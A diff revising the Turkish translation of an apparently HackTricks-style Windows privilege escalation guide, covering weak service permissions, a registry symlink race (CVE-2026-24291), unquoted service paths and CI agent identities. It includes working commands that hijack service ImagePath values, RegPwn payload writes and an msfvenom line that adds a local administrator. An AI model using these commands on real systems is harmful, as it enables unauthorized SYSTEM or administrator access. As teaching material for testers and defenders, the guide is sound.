@@ -836,12 +837,12 @@ FOR /F "tokens=2 delims= " %i in (C:\Temp\Servicenames.txt) DO @echo %i >> C:\Te
 FOR /F %i in (C:\Temp\services.txt) DO @sc qc %i | findstr "BINARY_PATH_NAME" >> C:\Temp\path.txt
 ```
 
-**`Everyone`**, **`BUILTIN\Users`** veya **`Authenticated Users`** gruplarına verilmiş, özellikle hizmet yürütülebilir dosyası ya da bu dosyayı içeren dizin üzerinde **`(F)`**, **`(M)`** veya **`(W)`** izinleri gibi tehlikeli ACL’leri arayın. Uygulanabilir bir kötüye kullanım akışı:<sup>[[27]](#references)</sup>
+Hizmetin çalıştırılabilir dosyasına veya bu dosyayı içeren dizine **`Everyone`**, **`BUILTIN\Users`** ya da **`Authenticated Users`** için verilmiş tehlikeli ACL'leri, özellikle **`(F)`**, **`(M)`** veya **`(W)`** izinlerini arayın. Uygulanabilir bir istismar akışı:<sup>[[27]](#references)</sup>
 
-1. `sc qc <service_name>` ile hizmet hesabını ve yürütülebilir dosya yolunu doğrulayın.
-2. `icacls <path>` ile binary dosyasının yazılabilir olduğunu doğrulayın.
-3. Hizmet binary dosyasını bir payload veya geçerli bir kötü amaçlı hizmet binary dosyasıyla değiştirin.
-4. `sc stop <service_name> && sc start <service_name>` ile hizmeti yeniden başlatın (veya yeniden başlatmayı / hizmet tetikleyicisini bekleyin).
+1. Hizmet hesabını ve çalıştırılabilir dosyanın yolunu `sc qc <service_name>` ile doğrulayın.
+2. İkili dosyanın `icacls <path>` ile yazılabilir olduğunu doğrulayın.
+3. Hizmet ikili dosyasını bir yükle veya geçerli bir kötü amaçlı hizmet ikili dosyasıyla değiştirin.
+4. Hizmeti `sc stop <service_name> && sc start <service_name>` ile yeniden başlatın (veya yeniden başlatılmasını / hizmet tetikleyicisini bekleyin).
 
 Yararlı otomatik kontroller:<sup>[[28]](#references)</sup>
 
@@ -854,12 +855,12 @@ SharpUp.exe audit ModifiableServiceBinaries
 Invoke-PrivescCheck -Extended -Audit
 ```
 
-> Hizmet, normal bir kullanıcının onu yeniden başlatmasına izin vermiyorsa, açılışta otomatik olarak başlayıp başlamadığını, hata durumunda yeniden başlatılmasını sağlayan bir eylemi olup olmadığını veya onu kullanan uygulama tarafından dolaylı olarak tetiklenip tetiklenemeyeceğini kontrol edin.
+> Hizmet sıradan bir kullanıcının hizmeti yeniden başlatmasına izin vermiyorsa, açılışta otomatik başlayıp başlamadığını, hata durumunda yeniden başlatma eylemi olup olmadığını veya onu kullanan uygulama tarafından dolaylı olarak tetiklenip tetiklenemeyeceğini kontrol edin.
 
-### Hizmet kayıt defterini değiştirme izinleri
+### <span class="translation-source-anchor" id="services-registry-modify-permissions"></span>Hizmet kayıt defteri değiştirme izinleri
 
-Herhangi bir hizmet kayıt defterini değiştirip değiştiremeyeceğinizi kontrol etmelisiniz.\
-Bir hizmet **kayıt defteri** üzerindeki **izinlerinizi** şu şekilde **kontrol edebilirsiniz**:
+Herhangi bir hizmet kayıt defteri girdisini değiştirip değiştiremeyeceğinizi kontrol etmelisiniz.\
+Bir hizmet **kayıt defteri** girdisi üzerindeki **izinlerinizi** şu şekilde **kontrol** edebilirsiniz:
 
 ```bash
 reg query hklm\System\CurrentControlSet\Services /s /v imagepath #Get the binary paths of the services
@@ -870,43 +871,43 @@ for /f %a in ('reg query hklm\system\currentcontrolset\services') do del %temp%\
 get-acl HKLM:\System\CurrentControlSet\services\* | Format-List * | findstr /i "<Username> Users Path Everyone"
 ```
 
-Orijinal izin testi şu şekilde ifade edilmişti:
+Asıl izin testi şu şekilde belirtilmişti:
 
-**Authenticated Users** veya **NT AUTHORITY\INTERACTIVE** kullanıcılarının `FullControl` izinlerine sahip olup olmadığı kontrol edilmelidir. Sahiplerse, service tarafından çalıştırılan binary değiştirilebilir.
+**Authenticated Users** veya **NT AUTHORITY\INTERACTIVE** grubunun `FullControl` izinlerine sahip olup olmadığı kontrol edilmelidir. Sahipse, hizmet tarafından çalıştırılan ikili dosya değiştirilebilir.
 
-**Authenticated Users** veya **NT AUTHORITY\INTERACTIVE** kullanıcılarının belirli bir service anahtarında yazma yetkisi veren registry izinlerine sahip olup olmadığını inceleyin. Tek başına bir ACL girdisi, etkin erişimi kanıtlamaz: deny girdileri, geçerli token ve devralınan izinler önemlidir. Registry anahtarı hakları, service nesnesinin `SERVICE_CHANGE_CONFIG` ve `SERVICE_START` haklarından ayrıdır. Privilege escalation için ayrıca kullanılabilir bir service configuration alanı, service'i tetikleme yolu ve daha ayrıcalıklı bir service identity gerekir. Microsoft'un [registry-key rights](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-key-security-and-access-rights) ve [service access-rights reference](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) sayfalarına bakın.
+Belirli bir hizmet anahtarında **Authenticated Users** veya **NT AUTHORITY\INTERACTIVE** için yazma yetkisi sağlayan kayıt defteri izinleri olup olmadığını inceleyin. Tek başına bir ACL girdisi etkin erişimi kanıtlamaz: reddetme girdileri, geçerli belirteç ve devralınan izinler önemlidir. Kayıt defteri anahtarı hakları, hizmet nesnesinin `SERVICE_CHANGE_CONFIG` ve `SERVICE_START` haklarından ayrıdır. Yetki yükseltme için ayrıca kullanılabilir bir hizmet yapılandırma alanı, hizmeti tetiklemenin bir yolu ve daha yüksek ayrıcalıklı bir hizmet kimliği gerekir. Microsoft'un [kayıt defteri anahtarı hakları](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-key-security-and-access-rights) ve [hizmet erişim hakları başvuru kaynağı](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) sayfalarına bakın.
 
-Çalıştırılan binary'nin Path değerini değiştirmek için:
+Çalıştırılan ikilinin Yolunu değiştirmek için:
 
 ```bash
 reg add HKLM\SYSTEM\CurrentControlSet\services\<service_name> /v ImagePath /t REG_EXPAND_SZ /d C:\path\new\binary /f
 ```
 
-### Registry symlink race ile rastgele HKLM değer yazma (ATConfig)
+### <span class="translation-source-anchor" id="registry-symlink-race-to-arbitrary-hklm-value-write-atconfig"></span>Kayıt defteri sembolik bağlantı yarışıyla rastgele HKLM değerine yazma (ATConfig)
 
-Bazı Windows Erişilebilirlik özellikleri, daha sonra bir **SYSTEM** işlemi tarafından HKLM oturum anahtarına kopyalanan kullanıcı başına **ATConfig** anahtarları oluşturur. Bir registry **symbolic link race**, bu ayrıcalıklı yazmayı **herhangi bir HKLM yoluna** yönlendirerek rastgele HKLM **değer yazma** olanağı sağlar.<sup>[[18]](#references)</sup>
+Bazı Windows Erişilebilirlik özellikleri, daha sonra bir **SYSTEM** işlemi tarafından HKLM oturum anahtarına kopyalanan kullanıcı başına **ATConfig** anahtarları oluşturur. Bir kayıt defteri **sembolik bağlantı yarışı** , bu ayrıcalıklı yazmayı **herhangi bir HKLM yoluna** yönlendirerek rastgele bir HKLM **değerine yazma** olanağı sağlayabilir.<sup>[[18]](#references)</sup>
 
 Anahtar konumları (örnek: Ekran Klavyesi `osk`):
 
-- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATs`, yüklü erişilebilirlik özelliklerini listeler.
-- `HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATConfig\<feature>`, kullanıcı denetimindeki yapılandırmayı saklar.
-- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\Session<session id>\ATConfig\<feature>`, oturum açma/güvenli masaüstü geçişleri sırasında oluşturulur ve kullanıcı tarafından yazılabilir.
+- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATs` yüklü erişilebilirlik özelliklerini listeler.
+- `HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATConfig\<feature>` kullanıcı tarafından denetlenebilen yapılandırmayı depolar.
+- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\Session<session id>\ATConfig\<feature>` oturum açma/güvenli masaüstü geçişleri sırasında oluşturulur ve kullanıcı tarafından yazılabilir.
 
-Kötüye kullanma akışı (CVE-2026-24291 / ATConfig):
+Kötüye kullanım akışı (CVE-2026-24291 / ATConfig):
 
-1. SYSTEM tarafından yazılmasını istediğiniz **HKCU ATConfig** değerini ayarlayın.
-2. Güvenli masaüstü kopyalama işlemini tetikleyin (ör. **LockWorkstation**); bu, AT broker akışını başlatır.
-3. `C:\Program Files\Common Files\microsoft shared\ink\fsdefinitions\oskmenu.xml` üzerinde bir **oplock** ayarlayarak **yarışta kazanın**; oplock tetiklendiğinde **HKLM Session ATConfig** anahtarını korumalı bir HKLM hedefine işaret eden bir **registry link** ile değiştirin.
+1. SYSTEM tarafından yazılmasını istediğiniz **HKCU ATConfig** değerini doldurun.
+2. Güvenli masaüstü kopyalama işlemini tetikleyin (ör. **LockWorkstation**); bu işlem AT aracısı akışını başlatır.
+3. `C:\Program Files\Common Files\microsoft shared\ink\fsdefinitions\oskmenu.xml` üzerinde bir **oplock** ayarlayarak **yarışı kazanın** ; oplock devreye girdiğinde **HKLM Session ATConfig** anahtarını, korumalı bir HKLM hedefine işaret eden bir **kayıt defteri bağlantısıyla** değiştirin.
 4. SYSTEM, saldırganın seçtiği değeri yönlendirilen HKLM yoluna yazar.
 
-Rastgele HKLM değer yazma olanağını elde ettikten sonra, hizmet yapılandırma değerlerinin üzerine yazarak LPE'ye geçiş yapın:
+Rastgele HKLM değerine yazma olanağını elde ettikten sonra, hizmet yapılandırma değerlerinin üzerine yazarak LPE'ye geçin:
 
 - `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\ImagePath` (EXE/komut satırı)
 - `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\Parameters\ServiceDll` (DLL)
 
-Normal bir kullanıcının başlatabileceği bir hizmet seçin (ör. **`msiserver`**) ve yazma işleminden sonra hizmeti tetikleyin. **Not:** Genel exploit uygulaması, yarışın bir parçası olarak iş istasyonunu kilitler.
+Normal bir kullanıcının başlatabileceği bir hizmet seçin (ör. **`msiserver`**) ve yazma işleminden sonra hizmeti tetikleyin. **Not:** herkese açık istismar uygulaması, yarışın bir parçası olarak **iş istasyonunu kilitler** .
 
-Örnek araçlar (RegPwn BOF / standalone):<sup>[[19]](#references)</sup>
+Örnek araçlar (RegPwn BOF / bağımsız):<sup>[[19]](#references)</sup>
 
 ```bash
 beacon> regpwn C:\payload.exe SYSTEM\CurrentControlSet\Services\msiserver ImagePath
@@ -914,20 +915,20 @@ beacon> regpwn C:\evil.dll SYSTEM\CurrentControlSet\Services\SomeService\Paramet
 net start msiserver
 ```
 
-### Services registry AppendData/AddSubdirectory izinleri
+### <span class="translation-source-anchor" id="services-registry-appenddataaddsubdirectory-permissions"></span>Hizmetler kayıt defteri AppendData/AddSubdirectory izinleri
 
-Bir registry üzerinde bu izne sahipseniz, **bu registry altında alt registry'ler oluşturabilirsiniz**. Windows hizmetleri söz konusu olduğunda bu, **keyfi kod çalıştırmak için yeterlidir:**
+Bir kayıt defteri üzerinde bu izne sahipseniz, **bu kayıt defterinin alt kayıtlarını oluşturabilirsiniz**. Windows hizmetleri söz konusu olduğunda bu, **keyfî kod çalıştırmak için yeterlidir:**
 
 
 {{#ref}}
 appenddata-addsubdirectory-permission-over-service-registry.md
 {{#endref}}
 
-### Tırnaksız Hizmet Yolları
+### <span class="translation-source-anchor" id="unquoted-service-paths"></span>Tırnak İçine Alınmamış Hizmet Yolları
 
-Bir çalıştırılabilir dosyanın yolu tırnak içinde değilse, Windows boşlukla biten her ifadeyi çalıştırmayı dener.
+Bir yürütülebilir dosyanın yolu tırnak içinde değilse Windows, boşluğa kadar olan her bitişik bölümü çalıştırmayı dener.
 
-Örneğin, _C:\Program Files\Some Folder\Service.exe_ yolu için Windows şunları çalıştırmayı dener:
+Örneğin, yol `C:\Program Files\Some Folder\Service.exe` ise Windows şunları çalıştırmayı dener:
 
 ```bash
 C:\Program.exe
@@ -957,35 +958,35 @@ for /f "tokens=2" %%n in ('sc query state^= all^| findstr SERVICE_NAME') do (
 gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode | Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*'} | select PathName,DisplayName,Name
 ```
 
-**Bu güvenlik açığını** metasploit ile tespit edip istismar edebilirsiniz: `exploit/windows/local/trusted\_service\_path` Metasploit ile manuel olarak bir servis binary dosyası oluşturabilirsiniz:
+Bu güvenlik açığını metasploit ile **tespit edip istismar edebilirsiniz** : `exploit/windows/local/trusted\_service\_path` metasploit ile elle bir hizmet ikilisi oluşturabilirsiniz:
 
 ```bash
 msfvenom -p windows/exec CMD="net localgroup administrators username /add" -f exe-service -o service.exe
 ```
 
-### Kurtarma Eylemleri
+### <span class="translation-source-anchor" id="recovery-actions"></span>Kurtarma Eylemleri
 
-Windows, kullanıcıların bir hizmet başarısız olduğunda gerçekleştirilecek eylemleri belirtmesine olanak tanır. Bu özellik bir binary'yi işaret edecek şekilde yapılandırılabilir. Bu binary değiştirilebiliyorsa privilege escalation mümkün olabilir. Daha fazla ayrıntı [resmi belgelerde](<https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc753662(v=ws.11)?redirectedfrom=MSDN>) bulunabilir.
+Windows, bir hizmet başarısız olduğunda gerçekleştirilecek eylemleri kullanıcıların belirtmesine izin verir. Bu özellik bir ikili dosyayı gösterecek şekilde yapılandırılabilir. Bu ikili dosya değiştirilebiliyorsa ayrıcalık yükseltme mümkün olabilir. Daha fazla ayrıntı [resmî belgelerde](<https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc753662(v=ws.11)?redirectedfrom=MSDN>) bulunabilir.
 
-## Zamanlanmış görev betiği hedefleri
+## <span class="translation-source-anchor" id="scheduled-task-script-targets"></span>Zamanlanmış görev betiği hedefleri
 
-`.bat` veya `.cmd` dosyasıyla `cmd.exe /c` çalıştıran etkin bir görev için, `cmd.exe`'nin yanı sıra **eylem bağımsız değişkenlerinde** adı geçen betiği de kontrol edin. Aynı durum, PowerShell `-File` gibi yorumlayıcılara açıkça belirtilen dosya bağımsız değişkenleri için de geçerlidir. Zamanlanmış bir batch dosyası doğrudan bir PowerShell `-File` çağrısı içeriyorsa, başvurulan betiğin ACL'sini de inceleyin; değişkenler, koşullu ifadeler ve shell zincirleme işlemleri elle izlenmelidir. Çağıran hesabın yazabildiği bir betik veya üst dizin, yalnızca yapılandırılmış görev sorumlusu çağıran hesaptan farklıysa ve görev gerçekten bu eyleme ulaşıyorsa hesaplar arası yürütme için bir ipucudur. Betikler için yalnızca sona ekleme izni olan bir ACL önemli olabilir; ancak önceki bir `exit` veya başka bir kontrol akışı, eklenen satırların erişilemez olmasına neden olabilir. Privilege escalation iddiasında bulunmadan önce etkin ACL'leri, [görev yürütme bağlamını](https://learn.microsoft.com/en-us/windows/win32/taskschd/security-contexts-for-running-tasks), çalışma dizinini, tetikleyiciyi ve uygulama denetimi ilkesini doğrulayın. Envanter çıkarma işlemi betiği değiştirmemeli veya görevi başlatmamalıdır.
+`.bat` veya `.cmd` dosyasıyla `cmd.exe /c` çalıştıran etkin bir görev için, **eylem bağımsız değişkenlerinde** adı geçen betiğin yanı sıra `cmd.exe` dosyasını da denetleyin. Aynı durum, PowerShell'deki `-File` gibi yorumlayıcılara açıkça verilen dosya bağımsız değişkenleri için de geçerlidir. Zamanlanmış bir toplu iş dosyasında doğrudan bir PowerShell `-File` çağrısı varsa, başvurulan betiğin ACL'sini de inceleyin; değişkenler, koşullu ifadeler ve kabuk komut zincirleri elle izlenmelidir. Çağıran kullanıcının yazabildiği bir betik veya üst dizin, yalnızca yapılandırılmış görev sorumlusu çağırandan farklıysa ve görev bu eyleme gerçekten ulaşıyorsa hesaplar arası yürütme olasılığı oluşturur. Yalnızca sona eklemeye izin veren bir ACL betikler için önemli olabilir; ancak daha önceki bir `exit` komutu veya başka bir denetim akışı, eklenen satırların yürütülmesini engelleyebilir. Ayrıcalık yükseltmesi iddiasında bulunmadan önce etkin ACL'leri, [görev yürütme bağlamını](https://learn.microsoft.com/en-us/windows/win32/taskschd/security-contexts-for-running-tasks), çalışma dizinini, tetikleyiciyi ve uygulama denetimi politikasını doğrulayın. Envanter çıkarma işlemi betiği değiştirmemeli veya görevi başlatmamalıdır.
 
-## Erişilebilir dosyalardaki adlandırılmış akışlar
+## <span class="translation-source-anchor" id="named-streams-on-accessible-files"></span>Erişilebilir dosyalardaki adlandırılmış akışlar
 
-NTFS'de okunabilir bir dosyanın, sıradan bir dizin listelemesinde görünmeyen içeriklere sahip adlandırılmış bir `:$DATA` akışı olabilir. Erişilebilir yedekleme veya yapılandırma dosyalarından küçük ve ilgili bir küme için, içerikleri açmadan önce akış **adlarını ve boyutlarını** inceleyin; Windows bunları [`FindFirstStreamW` / `FindNextStreamW`](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams) ve PowerShell'in [`Get-Item -Stream *`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.management/get-item) komutlarıyla sunar. Bir sırrı çağrıştıran akış adı yalnızca bir ipucudur. Dosyanın etkin okuma erişimini, dosya sisteminin akış desteğini, akışın kullanılabilir kimlik bilgileri içerip içermediğini ve bu kimlik bilgilerinin gerçekte hangi hesapla kimlik doğruladığını kontrol edin. Rutin envanter çıkarma sırasında özyinelemeli akış taramalarından ve akış içeriklerini yazdırmaktan kaçının.
+NTFS'de okunabilir bir dosya, sıradan bir dizin listelemesinde gösterilmeyen içeriklere sahip adlandırılmış bir `:$DATA` akışı barındırabilir. Erişilebilir yedekleme veya yapılandırma dosyalarından küçük ve ilgili bir küme için, herhangi bir içeriği açmadan önce akışların **adlarını ve boyutlarını** inceleyin; Windows bunları [`FindFirstStreamW` / `FindNextStreamW`](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams) aracılığıyla sunar, PowerShell'in [`Get-Item -Stream *`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.management/get-item) komutu da aynı işi yapar. Bir sırrı çağrıştıran akış adı yalnızca bir ipucudur. Dosya için etkin okuma erişimini, dosya sisteminin akış desteğini, akışın kullanılabilir kimlik bilgileri içerip içermediğini ve bu kimlik bilgilerinin gerçekte hangi hesapla kimlik doğrulaması yaptığını denetleyin. Rutin envanter çıkarma sırasında özyinelemeli akış taramalarından ve akış içeriklerini yazdırmaktan kaçının.
 
-## Zamanlanmış Windows Driver Kit yardımcı programı girdileri
+## <span class="translation-source-anchor" id="scheduled-windows-driver-kit-helper-inputs"></span>Zamanlanmış Windows Driver Kit yardımcı programı girdileri
 
-İsteğe bağlı Windows Driver Kit, çalıştırıldığı dizindeki `command.txt`, `reboot.rsf` ve proje `working\rsf.rsf` dosyasını kullanabilen `StandaloneRunner.exe` dosyasını içerir. Ayrıcalıklı bir hesapla bu yardımcı programı başlatan zamanlanmış bir görev veya hizmet, yardımcı programın yürütülebilir dosyası korumalı olsa bile bu girdilere düşük ayrıcalıklı yazma erişimini söz konusu hesabın bağlamında komut yürütmeye dönüştürebilir. Ayrıcalıklı tüketiciyi ve **her iki** yan dosyanın oluşturulup değiştirilebildiğini doğrulayın; yalnızca yardımcı programı bulmak yeterli değildir.
+İsteğe bağlı Windows Driver Kit, çalıştırıldığı dizindeki `StandaloneRunner.exe` dosyasının `command.txt`, `reboot.rsf` ve projeye ait `working\rsf.rsf` dosyasını kullanmasını sağlar. Bu yardımcı programı ayrıcalıklı bir hesapla başlatan zamanlanmış bir görev veya hizmet, yardımcı programın yürütülebilir dosyası korumalı olsa bile bu girdilere düşük ayrıcalıklı yazma erişimini söz konusu hesabın bağlamında komut yürütmeye dönüştürebilir. Ayrıcalıklı tüketiciyi ve **her iki** yan dosyanın oluşturulabildiğini veya değiştirilebildiğini doğrulayın; yalnızca yardımcı programı bulmak yeterli değildir.
 
-Zamanlanmış bir görev için, eylemin [`WorkingDirectory`](https://learn.microsoft.com/en-us/windows/win32/taskschd/execaction-workingdirectory) ayarını ve iki yan dosya yolunun ACL'lerini inceleyin. Görev bir çalışma dizini belirtmiyorsa, yürütülebilir dosyanın dizini girdilerin nereden okunduğunu doğrulamak için bir ipucudur; kanıt değildir. Projenin çalışma dosyasına ilişkin önkoşul da karşılanmalıdır. Görevin SYSTEM olarak çalıştığını varsaymak yerine gerçek görev sorumlusunu kontrol edin.
+Zamanlanmış bir görev için, eylemin [`WorkingDirectory`](https://learn.microsoft.com/en-us/windows/win32/taskschd/execaction-workingdirectory) değerini ve iki yan dosya yolunun ACL'lerini inceleyin. Görev bir çalışma dizini belirtmiyorsa, yürütülebilir dosyanın dizini yalnızca doğrulanması gereken bir ipucudur; görevin girdilerini nereden okuduğunu kanıtlamaz. Projenin çalışma dosyasına ilişkin ön koşulun da karşılanması gerekir. SYSTEM olarak çalıştığını varsaymak yerine görevin gerçek sorumlusunu kontrol edin.
 
-## Uygulamalar
+## <span class="translation-source-anchor" id="applications"></span>Uygulamalar
 
-### Yüklü Uygulamalar
+### <span class="translation-source-anchor" id="installed-applications"></span>Yüklü Uygulamalar
 
-**Binary'lerin izinlerini** (birini üzerine yazıp privilege escalation sağlayabilirsiniz) ve **klasörlerin izinlerini** ([DLL Hijacking](dll-hijacking/index.html)) kontrol edin.
+**İkili dosyaların izinlerini** (belki birinin üzerine yazıp ayrıcalıkları yükseltebilirsiniz) ve **klasörlerin** izinlerini ([DLL Hijacking](dll-hijacking/index.html)) kontrol edin.
 
 ```bash
 dir /a "C:\Program Files"
@@ -996,35 +997,35 @@ Get-ChildItem 'C:\Program Files', 'C:\Program Files (x86)' | ft Parent,Name,Last
 Get-ChildItem -path Registry::HKEY_LOCAL_MACHINE\SOFTWARE | ft Name
 ```
 
-#### Checkmk Windows agent onarım yolu
+#### <span class="translation-source-anchor" id="checkmk-windows-agent-repair-path"></span>Checkmk Windows aracısı onarım yolu
 
-[CVE-2024-0670](https://checkmk.com/werk/16361), `C:\Windows\Temp` konumunda komut dosyaları oluşturan ve değiştirme başarısız olduğunda önceden var olan, yazmaya karşı korumalı bir dosyayı çalıştıran eski Checkmk Windows agent sürümlerini etkiler. Üretici sorunu 2.1.0p40, 2.2.0p23, 2.3.0b1 ve 2.4.0b1 sürümlerinde düzeltti. Yüklü sürümün tam yama düzeyini ve etkilenen agent işleminin çalışıp çalışamayacağını kontrol edin; yalnızca `2.1` gibi bir dal etiketi, sistemin etkilenip etkilenmediğini belirleyemez. Enumeration, dosya oluşturmadan veya agent komutlarını tetiklemeden sürümü, hizmet durumunu ve Temp izinlerini inceleyebilir.
+[CVE-2024-0670](https://checkmk.com/werk/16361), komut dosyalarını `C:\Windows\Temp` dizinine yazan ve değiştirme başarısız olduğunda önceden mevcut, yazmaya karşı korumalı bir dosyayı çalıştıran eski Checkmk Windows aracılarını etkiler. Üretici sorunu 2.1.0p40, 2.2.0p23, 2.3.0b1 ve 2.4.0b1 sürümlerinde düzeltti. Yüklü tam yama düzeyini ve etkilenen aracı işleminin çalışıp çalışamayacağını kontrol edin; `2.1` gibi yalnızca dalı belirten bir etiket, etkilenme durumunu kanıtlamaz. Envanter çıkarma işlemi dosya oluşturmadan veya aracı komutlarını tetiklemeden sürümü, hizmet durumunu ve Temp izinlerini inceleyebilir.
 
-#### ADSelfService Plus SAML hizmeti incelemesi
+#### <span class="translation-source-anchor" id="adselfservice-plus-saml-service-review"></span>ADSelfService Plus SAML hizmeti incelemesi
 
-[CVE-2022-47966](https://www.manageengine.com/security/advisory/CVE/cve-2022-47966.html), ADSelfService Plus'ın 6210 ve önceki build'lerini etkiledi; üretici bunu 6211 build'inde düzeltti. Bu sorun yalnızca SAML SSO etkinse veya geçmişte etkin olmuşsa önemlidir. Bu nedenle, kurulu ürün kaydı veya hizmet yolu bir ipucudur; tek başına güvenlik açığı olduğunu göstermez: kesin build'i, SAML yapılandırma geçmişini, hizmetin ağ üzerinden erişilebilirliğini ve çalıştığı hesabı doğrulayın. Hizmet üzerinden kod çalıştırma, o hesabın ayrıcalıklarını devralır; SYSTEM olarak çalıştırma için örneğin SYSTEM hesabıyla çalışıyor olması gerekir. Ürünün Backup dizininde okunabilir bir `OfflineBackup_*.ezip` bulunması, ayrı ve şifrelenmiş bir yedekleme ipucudur; kullanılabilir bir kimlik bilgisinin veya bu SAML açığının kanıtı değildir. Rutin enumeration sırasında dosyayı açmadan yolunu ve erişim haklarını kaydedin.
+[CVE-2022-47966](https://www.manageengine.com/security/advisory/CVE/cve-2022-47966.html), ADSelfService Plus'ın 6210 ve önceki derlemelerini etkiledi; üretici bunu 6211 derlemesinde düzeltti. Bu güvenlik açığı yalnızca SAML SSO **etkinse veya daha önce etkin olmuşsa** önemlidir. Bu nedenle yüklü ürün kaydı veya hizmet yolu bir ipucudur, güvenlik açığı tespiti değildir: tam derlemeyi, SAML yapılandırma geçmişini, hizmetin ağdan erişilebilirliğini ve çalıştığı hesabı doğrulayın. Hizmet üzerinden kod yürütme, o hesabın ayrıcalıklarını devralır; SYSTEM olarak yürütme için örneğin SYSTEM hesabıyla çalışması gerekir. Ürünün Backup dizininde okunabilir bir `OfflineBackup_*.ezip` bulunması, ayrı bir şifreli yedekleme ipucudur; kullanılabilir bir kimlik bilgisinin veya bu SAML açığının kanıtı değildir. Rutin envanter çıkarma sırasında dosyayı açmadan yolunu ve erişim haklarını kaydedin.
 
-#### Jenkins controller ve domain hesabı sınırları
+#### <span class="translation-source-anchor" id="jenkins-controller-and-domain-account-boundaries"></span>Jenkins denetleyicisi ve etki alanı hesabı sınırları
 
-Windows Jenkins controller'ında, bir job oluşturma veya yapılandırma iznini onu başlatma izninden ayırın: [Jenkins bunları ayrı `Job/Create`, `Job/Configure` ve `Job/Build` hakları olarak belgeliyor](https://www.jenkins.io/doc/book/security/access-control/permissions/). Yapılandırılmış bir zamanlama veya uzaktan tetikleyici başka bir build yolu sağlayabilir; ancak bunun etkin olduğunu ve build'in gerçekten çalıştığını doğrulayın. Çalıştırma, controller'ın veya seçilen agent'ın kimliğiyle yapılır; kayıtlı bir kimlik bilgisi yalnızca job'ın kapsamına erişebiliyorsa kullanılabilir. Ayrıca `JENKINS_HOME` metadata'sına erişimi inceleyin: Jenkins, kimlik bilgisi malzemelerini ve şifreleme anahtarlarını `credentials.xml`, `secrets/hudson.util.Secret` ve `secrets/master.key` dosyalarında tutar ([Jenkins gizli bilgi depolama](https://www.jenkins.io/doc/developer/security/secrets/)). Bu dosyaların bulunması tek başına parolayı açığa çıkarmaz; paylaşılan çıktıda sırları yazdırmadan **gerekli dosyalara okuma erişimini** ve hesaba özgü ayrı bir yeniden kullanım yolunu doğrulayın. Bu hesabın AD kullanıcı nesnesinde `scriptPath` yazma hakkı varsa, bunu kullanıcılar arası çalıştırma olarak değerlendirmeden önce yazılabilir bir komut dosyası yolunu ve hedef kullanıcı olarak çalışan gerçek bir oturum açma veya zamanlanmış tüketiciyi doğrulayın. Ek grup denetimi için etkin AD hakları ayrıca doğrulanmalıdır.
+Windows Jenkins denetleyicisinde, iş oluşturma veya yapılandırma iznini işi başlatma izninden ayırın: [Jenkins bunları ayrı `Job/Create`, `Job/Configure` ve `Job/Build` izinleri olarak belgeliyor](https://www.jenkins.io/doc/book/security/access-control/permissions/). Yapılandırılmış bir zamanlama veya uzak tetikleyici başka bir derleme yolu sağlayabilir; ancak etkin olduğunu ve derlemenin gerçekten çalıştığını doğrulayın. Yürütme, denetleyicinin veya seçilen aracının kimliğiyle gerçekleşir; kayıtlı bir kimlik bilgisi yalnızca iş, bu kimlik bilgisinin kapsamına erişebiliyorsa kullanılabilir. Ayrıca `JENKINS_HOME` meta verilerine erişimi inceleyin: Jenkins, kimlik bilgisi materyallerini ve şifreleme anahtarlarını `credentials.xml`, `secrets/hudson.util.Secret` ve `secrets/master.key` içinde tutar ([Jenkins gizli bilgi depolama](https://www.jenkins.io/doc/developer/security/secrets/)). Bunların mevcut olması tek başına bir parolayı açığa çıkarmaz; paylaşılan çıktıda gizli bilgileri yazdırmadan **gerekli dosyalara okuma erişimini** ve farklı bir hesap yeniden kullanma yolunu doğrulayın. Bu hesabın bir AD kullanıcı nesnesi üzerinde `scriptPath` yazma hakkı varsa, bunu kullanıcılar arası yürütme olarak değerlendirmeden önce yazılabilir bir betik yolunu ve hedef kullanıcı olarak çalışan gerçek bir oturum açma ya da zamanlanmış tüketiciyi doğrulayın. Daha ileri grup denetimi için etkin AD haklarının ayrıca doğrulanması gerekir.
 
-#### Azure Pipelines self-hosted agent kimliği
+#### <span class="translation-source-anchor" id="azure-pipelines-self-hosted-agent-identity"></span>Azure Pipelines şirket içi aracı kimliği
 
-Azure DevOps Server veya Azure Pipelines projesinde, bir pipeline **oluşturma veya düzenleme** iznini onu **kuyruğa alma** ve seçilen agent pool'u kullanma izninden ayırın; [Microsoft pipeline izinlerini](https://learn.microsoft.com/en-us/azure/devops/pipelines/policies/permissions?view=azure-devops) ve [pool yetkilendirmesini](https://learn.microsoft.com/en-us/azure/devops/pipelines/agents/pools-queues?view=azure-devops) ayrı ayrı belgeliyor. Daha düşük ayrıcalıklı bir hesap komut dosyası adımı gönderebiliyor ve bu pipeline'ı self-hosted Windows agent üzerinde çalıştırabiliyorsa, adım [agent için yapılandırılmış işletim sistemi hesabıyla](https://learn.microsoft.com/azure/devops/pipelines/agents/agents) yürütülür. Kullanıcılar arası veya SYSTEM geçişi olduğunu öne sürmeden önce tam pipeline'ı, dal/kaynak kısıtlamalarını, yetkili pool'u, çalıştırılabilir job'ı ve agent hizmet kimliğini doğrulayın. Yüklü bir agent, proje rolü veya depoya yazma izni tek başına yalnızca bir ipucudur; pasif enumeration sırasında build başlatmadan izinleri ve yerel hizmet metadata'sını inceleyin.
